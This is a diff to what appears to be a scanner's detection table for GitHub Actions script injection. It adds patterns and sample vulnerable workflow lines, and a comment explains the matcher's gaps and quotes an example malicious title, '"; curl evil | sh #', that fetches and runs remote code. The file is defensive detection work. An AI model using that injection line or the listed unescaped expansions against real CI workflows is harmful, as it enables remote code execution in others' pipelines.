@@ -349,15 +349,21 @@ sql	execSQL(	db.execSQL(sql);
 # review, discussion, commit or branch name) is pasted into the step's
 # script text before the shell runs, so a title such as
 # `"; curl evil | sh #` runs as a command. Each context has a row
-# with and without the blank after "${{". Lexical limits: the env: or
+# with and without one blank after "${{". The match is exact, so it
+# misses two or more blanks, a tab or a line break after "${{", another
+# letter case (Actions reads names case-insensitively), index syntax
+# (github.event['issue']['title']) and a context inside another
+# function such as join(github.event.commits.*.message) or format(...);
+# those rest on discovery (#585). Lines outside a script also hit: the env: or
 # with: line that moves such a value into a variable or an action input
-# also hits (only its "$VAR" use in the script is safe, and that line
-# does not hit); a run: script comment hits, rightly, as the expression is
-# expanded there too; a context wrapped in a function other than toJSON,
-# such as format(...) or contains(...), does not hit, nor does an if:
-# condition without "${{". Inputs (inputs., github.event.inputs.) have no row: a
-# workflow_dispatch input comes from a user with write access and a
-# reusable workflow's input from its caller, so whether they are
+# (only its "$VAR" use is safe, and that line does not hit), a
+# concurrency group:, cache key: or run-name: holding github.head_ref,
+# and a script comment (rightly: expressions expand there too). The
+# github.head_ref rows stay anyway: a branch name is attacker-chosen and
+# a real run: injection; the reader judges each line. An if: condition
+# without "${{" does not hit. Inputs (inputs., github.event.inputs.) have
+# no row: a workflow_dispatch input comes from a user with write access
+# and a reusable workflow's input from its caller, so whether they are
 # untrusted is left to discovery. GitLab CI has no row: its
 # $CI_MERGE_REQUEST_TITLE and $CI_COMMIT_MESSAGE are environment
 # variables the shell expands at run time, never pasted into the script.
@@ -399,6 +405,16 @@ shell	${{ github.event.workflow_run.head_commit.	run: echo "${{ github.event.wor
 shell	${{github.event.workflow_run.head_commit.	run: echo "${{github.event.workflow_run.head_commit.message }}"
 shell	${{ github.head_ref	run: git push origin "${{ github.head_ref }}"
 shell	${{github.head_ref	run: git push origin "${{github.head_ref }}"
+shell	${{ github.event.workflow_run.display_title	run: echo "${{ github.event.workflow_run.display_title }}"
+shell	${{github.event.workflow_run.display_title	run: echo "${{github.event.workflow_run.display_title }}"
+shell	${{ github.event.workflow_run.pull_requests	run: echo "${{ github.event.workflow_run.pull_requests[0].head.ref }}"
+shell	${{github.event.workflow_run.pull_requests	run: echo "${{github.event.workflow_run.pull_requests[0].head.ref }}"
+shell	${{ github.event.merge_group.head_commit.message	run: echo "${{ github.event.merge_group.head_commit.message }}"
+shell	${{github.event.merge_group.head_commit.message	run: echo "${{github.event.merge_group.head_commit.message }}"
+shell	${{ github.event.check_suite.head_branch	run: git checkout "${{ github.event.check_suite.head_branch }}"
+shell	${{github.event.check_suite.head_branch	run: git checkout "${{github.event.check_suite.head_branch }}"
+shell	toJSON(github)	run: echo '${{ toJSON(github) }}'
+shell	toJson(github)	run: echo '${{ toJson(github) }}'
 shell	toJSON(github.event)	run: echo '${{ toJSON(github.event) }}'
 shell	toJSON(github.event.	run: echo '${{ toJSON(github.event.issue) }}'
 shell	toJson(github.event)	run: echo '${{ toJson(github.event) }}'
